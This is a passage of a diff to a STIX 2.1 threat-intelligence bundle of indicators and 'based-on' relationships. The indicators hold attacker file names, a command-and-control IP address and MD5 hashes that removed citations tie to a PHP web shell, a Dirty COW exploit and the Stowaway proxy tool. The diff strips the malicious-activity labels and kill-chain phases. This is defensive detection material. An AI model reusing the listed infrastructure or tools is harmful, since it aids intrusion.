             "spec_version": "2.1",
             "id": "indicator--1835c5a8-a784-5f0b-8afe-48453156bd56",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.832726Z",
+            "created": "2026-12-27T12:31:14.093671Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.832726Z",
+            "modified": "2026-12-27T12:31:14.093671Z",
             "name": "Indicator: /tmp/mm.sh",
             "x_ctiparsor_mentions": [
                 {
@@ -2789,29 +2618,21 @@
                     "start": 13663
                 }
             ],
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:name = '/tmp/mm.sh']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
-            "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "On July 14, 2024, the cyber threat actors executed /tmp/mm.sh on the Web Server followed by an encoded command to execute Stowaway."
-                }
-            }
+            "valid_from": "2025-09-23T00:00:00Z"
         },
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--5c6a87cf-0901-4c42-a06e-30c6a36c2c11",
+            "id": "relationship--8d2c8750-1beb-4b78-b20c-0b5f75e04b3a",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.832962Z",
+            "created": "2026-12-27T12:31:14.093979Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.832962Z",
+            "modified": "2026-12-27T12:31:14.093979Z",
             "relationship_type": "based-on",
             "description": "**Indicator: /tmp/mm.sh** `based-on` **/tmp/mm.sh**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--1835c5a8-a784-5f0b-8afe-48453156bd56",
@@ -2824,11 +2645,11 @@
             "spec_version": "2.1",
             "id": "indicator--7d6bbfb0-4bdf-50ef-b341-8b9a9b227e7a",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.833115Z",
+            "created": "2026-12-27T12:31:14.094241Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.833115Z",
+            "modified": "2026-12-27T12:31:14.094241Z",
             "name": "Indicator: RingQ.exe",
             "x_ctiparsor_mentions": [
                 {
@@ -2838,38 +2659,21 @@
                     "start": 14082
                 }
             ],
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:name = 'RingQ.exe']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
-            "valid_from": "2025-09-23T00:00:00Z",
-            "kill_chain_phases": [
-                {
-                    "kill_chain_name": "mitre-attack",
-                    "phase_name": "defense-evasion"
-                }
-            ],
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "RingQ antivirus defense evasion tool (RingQ.exe, RingQ.rar)"
-                },
-                "kill_chain_phases": {
-                    "mitre-attack/defense-evasion": "RingQ antivirus defense evasion tool (RingQ.exe, RingQ.rar)"
-                }
-            }
+            "valid_from": "2025-09-23T00:00:00Z"
         },
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--d4fa6236-e071-4659-8635-0f24150ef58a",
+            "id": "relationship--aa088e7b-b991-49ed-8415-e31b992fcce6",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.833339Z",
+            "created": "2026-12-27T12:31:14.094556Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.833339Z",
+            "modified": "2026-12-27T12:31:14.094556Z",
             "relationship_type": "based-on",
             "description": "**Indicator: RingQ.exe** `based-on` **RingQ.exe**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--7d6bbfb0-4bdf-50ef-b341-8b9a9b227e7a",
@@ -2882,11 +2686,11 @@
             "spec_version": "2.1",
             "id": "indicator--0e91204c-20dc-5afa-a080-2d014fe55662",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.833475Z",
+            "created": "2026-12-27T12:31:14.094754Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.833475Z",
+            "modified": "2026-12-27T12:31:14.094754Z",
             "name": "Indicator: iox.rar",
             "x_ctiparsor_mentions": [
                 {
@@ -2896,29 +2700,21 @@
                     "start": 14121
                 }
             ],
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:name = 'iox.rar']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
-            "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "IOX proxy tool (iox.rar)"
-                }
-            }
+            "valid_from": "2025-09-23T00:00:00Z"
         },
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--697da901-37fe-4204-814c-49a5535b08d2",
+            "id": "relationship--b63661d0-55fd-4770-8b6f-7ec72b92e89c",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.833838Z",
+            "created": "2026-12-27T12:31:14.095097Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.833838Z",
+            "modified": "2026-12-27T12:31:14.095097Z",
             "relationship_type": "based-on",
             "description": "**Indicator: iox.rar** `based-on` **iox.rar**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--0e91204c-20dc-5afa-a080-2d014fe55662",
@@ -2931,11 +2727,11 @@
             "spec_version": "2.1",
             "id": "indicator--7ab1c507-04c5-5027-95f7-d1a0a3ae58ac",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.833986Z",
+            "created": "2026-12-27T12:31:14.095297Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.833986Z",
+            "modified": "2026-12-27T12:31:14.095297Z",
             "name": "Indicator: Rar.exe",
             "x_ctiparsor_mentions": [
                 {
@@ -2945,29 +2741,21 @@
                     "start": 14189
                 }
             ],
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:name = 'Rar.exe']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
-            "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "WinRAR archive tool (Rar.exe)"
-                }
-            }
+            "valid_from": "2025-09-23T00:00:00Z"
         },
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--fabe9e4a-3317-4aa7-9c8d-2405ccc8c592",
+            "id": "relationship--16a7af98-c8fa-4f12-86d5-f98a166e9716",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.834235Z",
+            "created": "2026-12-27T12:31:14.095719Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.834235Z",
+            "modified": "2026-12-27T12:31:14.095719Z",
             "relationship_type": "based-on",
             "description": "**Indicator: Rar.exe** `based-on` **Rar.exe**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--7ab1c507-04c5-5027-95f7-d1a0a3ae58ac",
@@ -2980,11 +2768,11 @@
             "spec_version": "2.1",
             "id": "indicator--82b791f9-4553-5cc7-9a96-344af0f00cca",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.8344Z",
+            "created": "2026-12-27T12:31:14.09593Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.8344Z",
+            "modified": "2026-12-27T12:31:14.09593Z",
             "name": "Indicator: agent.zip",
             "x_ctiparsor_mentions": [
                 {
@@ -2994,29 +2782,21 @@
                     "start": 14238
                 }
             ],
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:name = 'agent.zip']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
-            "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "Stowaway proxy tool (agent, agent.tar, agent.zip, agentu.exe)"
-                }
-            }
+            "valid_from": "2025-09-23T00:00:00Z"
         },
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--14f1fd5e-ed67-4522-a1c2-c7a8d7203baf",
+            "id": "relationship--f3bffcaf-b656-4915-a595-729de865a5fa",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.834636Z",
+            "created": "2026-12-27T12:31:14.0963Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.834636Z",
+            "modified": "2026-12-27T12:31:14.0963Z",
             "relationship_type": "based-on",
             "description": "**Indicator: agent.zip** `based-on` **agent.zip**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--82b791f9-4553-5cc7-9a96-344af0f00cca",
@@ -3029,11 +2809,11 @@
             "spec_version": "2.1",
             "id": "indicator--8c2b52cc-0a23-505e-af59-7b07eff60905",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.834786Z",
+            "created": "2026-12-27T12:31:14.096539Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.834786Z",
+            "modified": "2026-12-27T12:31:14.096539Z",
             "name": "Indicator: agentu.exe",
             "x_ctiparsor_mentions": [
                 {
@@ -3043,29 +2823,21 @@
                     "start": 14249
                 }
             ],
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:name = 'agentu.exe']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
-            "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "Stowaway proxy tool (agent, agent.tar, agent.zip, agentu.exe)"
-                }
-            }
+            "valid_from": "2025-09-23T00:00:00Z"
         },
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--fa0f8767-7283-4b7f-9cc1-114609259921",
+            "id": "relationship--41f86616-9fd8-4b45-adef-59521e6088cf",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.835012Z",
+            "created": "2026-12-27T12:31:14.096844Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.835012Z",
+            "modified": "2026-12-27T12:31:14.096844Z",
             "relationship_type": "based-on",
             "description": "**Indicator: agentu.exe** `based-on` **agentu.exe**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--8c2b52cc-0a23-505e-af59-7b07eff60905",
@@ -3078,11 +2850,11 @@
             "spec_version": "2.1",
             "id": "indicator--a606b18f-429e-5597-aeae-581cad91862b",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.835154Z",
+            "created": "2026-12-27T12:31:14.097049Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.835154Z",
+            "modified": "2026-12-27T12:31:14.097049Z",
             "name": "Indicator: t.py",
             "x_ctiparsor_mentions": [
                 {
@@ -3092,29 +2864,21 @@
                     "start": 14335
                 }
             ],
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:name = 't.py']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
-            "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "Various shell scripts (mm.sh, t.py, t1.sh, c.bat)"
-                }
-            }
+            "valid_from": "2025-09-23T00:00:00Z"
         },
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--ce349178-0284-4eb9-8d15-7fdee41ed520",
+            "id": "relationship--d1cda09d-0ca8-4126-ad5c-2bee8f6cfe62",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.835418Z",
+            "created": "2026-12-27T12:31:14.09741Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.835418Z",
+            "modified": "2026-12-27T12:31:14.09741Z",
             "relationship_type": "based-on",
             "description": "**Indicator: t.py** `based-on` **t.py**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--a606b18f-429e-5597-aeae-581cad91862b",
@@ -3127,11 +2891,11 @@
             "spec_version": "2.1",
             "id": "indicator--510bdd5b-3174-5ae6-bd0f-dc6cea12b8fe",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.835575Z",
+            "created": "2026-12-27T12:31:14.097632Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.835575Z",
+            "modified": "2026-12-27T12:31:14.097632Z",
             "name": "Indicator: t1.sh",
             "x_ctiparsor_mentions": [
                 {
@@ -3141,29 +2905,21 @@
                     "start": 14341
                 }
             ],
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:name = 't1.sh']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
-            "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "Various shell scripts (mm.sh, t.py, t1.sh, c.bat)"
-                }
-            }
+            "valid_from": "2025-09-23T00:00:00Z"
         },
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--c38cbdf8-03ec-4af5-b06e-705193349fba",
+            "id": "relationship--f571b6e5-4f6f-4aab-907b-992580b98f12",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.835805Z",
+            "created": "2026-12-27T12:31:14.098036Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.835805Z",
+            "modified": "2026-12-27T12:31:14.098036Z",
             "relationship_type": "based-on",
             "description": "**Indicator: t1.sh** `based-on` **t1.sh**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--510bdd5b-3174-5ae6-bd0f-dc6cea12b8fe",
@@ -3176,11 +2932,11 @@
             "spec_version": "2.1",
             "id": "indicator--3a81f19e-eb1f-5656-991e-d08700833909",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.835952Z",
+            "created": "2026-12-27T12:31:14.098323Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.835952Z",
+            "modified": "2026-12-27T12:31:14.098323Z",
             "name": "Indicator: c.bat",
             "x_ctiparsor_mentions": [
                 {
@@ -3190,29 +2946,21 @@
                     "start": 14348
                 }
             ],
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:name = 'c.bat']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
-            "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "Various shell scripts (mm.sh, t.py, t1.sh, c.bat)"
-                }
-            }
+            "valid_from": "2025-09-23T00:00:00Z"
         },
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--a0b860a0-3cb0-40a0-bd78-b047cbb01f6a",
+            "id": "relationship--2a078895-8198-43e9-9d01-80f4fafc7298",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.836172Z",
+            "created": "2026-12-27T12:31:14.098667Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.836172Z",
+            "modified": "2026-12-27T12:31:14.098667Z",
             "relationship_type": "based-on",
             "description": "**Indicator: c.bat** `based-on` **c.bat**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--3a81f19e-eb1f-5656-991e-d08700833909",
@@ -3225,33 +2973,16 @@
             "spec_version": "2.1",
             "id": "indicator--38232e35-2752-5e98-9376-01cc63fc3d72",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.836483Z",
+            "created": "2026-12-27T12:31:14.098937Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.836483Z",
+            "modified": "2026-12-27T12:31:14.098937Z",
             "name": "Indicator: 45.17.43.250",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[ipv4-addr:value = '45.17.43.250']",
-            "kill_chain_phases": [
-                {
-                    "kill_chain_name": "mitre-attack",
-                    "phase_name": "command-and-control"
-                }
-            ],
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "45.17.43.250 | IPv4 | Mid-July to early August 2024 | C2 Server IP Address"
-                },
-                "kill_chain_phases": {
-                    "mitre-attack/command-and-control": "45.17.43.250 | IPv4 | Mid-July to early August 2024 | C2 Server IP Address"
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 18194,
@@ -3264,13 +2995,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--b62e43eb-9359-417b-a56c-02de564ed5d0",
+            "id": "relationship--c03bef27-a9a4-407a-a25b-d4a2bacfbcb3",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.836959Z",
+            "created": "2026-12-27T12:31:14.099307Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.836959Z",
+            "modified": "2026-12-27T12:31:14.099307Z",
             "relationship_type": "based-on",
             "description": "**Indicator: 45.17.43.250** `based-on` **45.17.43.250**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--38232e35-2752-5e98-9376-01cc63fc3d72",
@@ -3283,24 +3014,16 @@
             "spec_version": "2.1",
             "id": "indicator--2ec9b4d1-6e0e-5f8a-9666-dfc07c22377f",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.837166Z",
+            "created": "2026-12-27T12:31:14.099535Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.837166Z",
+            "modified": "2026-12-27T12:31:14.099535Z",
             "name": "Indicator: feda15d3509b210cb05eacc22485a78c",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:hashes.MD5 = 'feda15d3509b210cb05eacc22485a78c']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "feda15d3509b210cb05eacc22485a78c | MD5 | Mid-July to early August 2024 | Generic PHP Web Shell"
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 18388,
@@ -3313,13 +3036,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--b1c15daf-be44-44e2-a279-3ac6bb0363ff",
+            "id": "relationship--5cf9cf28-2cdb-4183-9403-06ce025d07a6",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.837515Z",
+            "created": "2026-12-27T12:31:14.100191Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.837515Z",
+            "modified": "2026-12-27T12:31:14.100191Z",
             "relationship_type": "based-on",
             "description": "**Indicator: feda15d3509b210cb05eacc22485a78c** `based-on` **feda15d3509b210cb05eacc22485a78c**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--2ec9b4d1-6e0e-5f8a-9666-dfc07c22377f",
@@ -3332,24 +3055,16 @@
             "spec_version": "2.1",
             "id": "indicator--55c244de-3ecd-5e51-9afe-cf7c020d811a",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.837794Z",
+            "created": "2026-12-27T12:31:14.10058Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.837794Z",
+            "modified": "2026-12-27T12:31:14.10058Z",
             "name": "Indicator: c9f4c41c195b25675bfa860eb9b45945",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:hashes.MD5 = 'c9f4c41c195b25675bfa860eb9b45945']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "C9F4C41C195B25675BFA860EB9B45945 | MD5 | Mid-July to early August 2024 | Linux Exploit CVE-2016-5195"
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 18484,
@@ -3362,13 +3077,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--eb781414-0a1f-4e23-9208-d60a6a41bb37",
+            "id": "relationship--e724ebac-783c-4b7b-b7d5-a266df58aaac",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.838208Z",
+            "created": "2026-12-27T12:31:14.100964Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.838208Z",
+            "modified": "2026-12-27T12:31:14.100964Z",
             "relationship_type": "based-on",
             "description": "**Indicator: c9f4c41c195b25675bfa860eb9b45945** `based-on` **c9f4c41c195b25675bfa860eb9b45945**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--55c244de-3ecd-5e51-9afe-cf7c020d811a",
@@ -3381,24 +3096,16 @@
             "spec_version": "2.1",
             "id": "indicator--9364a076-8657-5771-8a9c-f99c101dcb13",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.83841Z",
+            "created": "2026-12-27T12:31:14.101231Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.83841Z",
+            "modified": "2026-12-27T12:31:14.101231Z",
             "name": "Indicator: b7b3647e06f23b9e83d0b1cce3e71642",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:hashes.MD5 = 'b7b3647e06f23b9e83d0b1cce3e71642']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "B7B3647E06F23B9E83D0B1CCE3E71642 | MD5 | Mid-July to early August 2024 | Dirtycow"
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 18586,
@@ -3411,13 +3118,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--38cc0c68-dba1-4341-ae02-71546aca1b09",
+            "id": "relationship--32329cd9-8e6b-4ba2-be32-1f2120416127",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.838727Z",
+            "created": "2026-12-27T12:31:14.101639Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.838727Z",
+            "modified": "2026-12-27T12:31:14.101639Z",
             "relationship_type": "based-on",
             "description": "**Indicator: b7b3647e06f23b9e83d0b1cce3e71642** `based-on` **b7b3647e06f23b9e83d0b1cce3e71642**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--9364a076-8657-5771-8a9c-f99c101dcb13",
@@ -3430,24 +3137,16 @@
             "spec_version": "2.1",
             "id": "indicator--e1890abc-5796-5490-8a2e-1097aeec9d51",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.838892Z",
+            "created": "2026-12-27T12:31:14.102068Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.838892Z",
+            "modified": "2026-12-27T12:31:14.102068Z",
             "name": "Indicator: 64e3a3458b3286caaac821c343d4b208",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:hashes.MD5 = '64e3a3458b3286caaac821c343d4b208']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "64e3a3458b3286caaac821c343d4b208 | MD5 | Mid-July to early August 2024 | Stowaway Proxy Tool"
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 18669,
@@ -3460,13 +3159,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--a0fb3072-8a77-4014-a37e-10469a11772a",
+            "id": "relationship--f8683038-e570-4b1d-9ccc-c7ccb4f0298c",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.839186Z",
+            "created": "2026-12-27T12:31:14.102605Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.839186Z",
+            "modified": "2026-12-27T12:31:14.102605Z",
             "relationship_type": "based-on",
             "description": "**Indicator: 64e3a3458b3286caaac821c343d4b208** `based-on` **64e3a3458b3286caaac821c343d4b208**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--e1890abc-5796-5490-8a2e-1097aeec9d51",
@@ -3479,24 +3178,16 @@
             "spec_version": "2.1",
             "id": "indicator--7fe97561-efe8-56fe-8751-c184db92be21",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.839348Z",
+            "created": "2026-12-27T12:31:14.103114Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-25T01:53:26.839348Z",
+            "modified": "2026-12-27T12:31:14.103114Z",
             "name": "Indicator: 20b70dac937377b6d0699a44721acd80",
-            "indicator_types": [
-                "malicious-activity"
-            ],
             "pattern": "[file:hashes.MD5 = '20b70dac937377b6d0699a44721acd80']",
             "pattern_type": "stix",
             "pattern_version": "2.1",
             "valid_from": "2025-09-23T00:00:00Z",
-            "x_ctiparsor_citations": {
-                "indicator_types": {
-                    "malicious-activity": "20b70dac937377b6d0699a44721acd80 | MD5 | Mid-July to early August 2024 | Unknown Downloaded Executable"
-                }
-            },
             "x_ctiparsor_mentions": [
                 {
                     "end": 18763,
@@ -3509,13 +3200,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--40c99ae7-0d80-4399-ace5-a5dff8f71141",
+            "id": "relationship--95c27089-4e29-4fa4-b654-48170b667234",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-25T01:53:26.839641Z",
+            "created": "2026-12-27T12:31:14.10357Z",
             "object_marking_refs": [
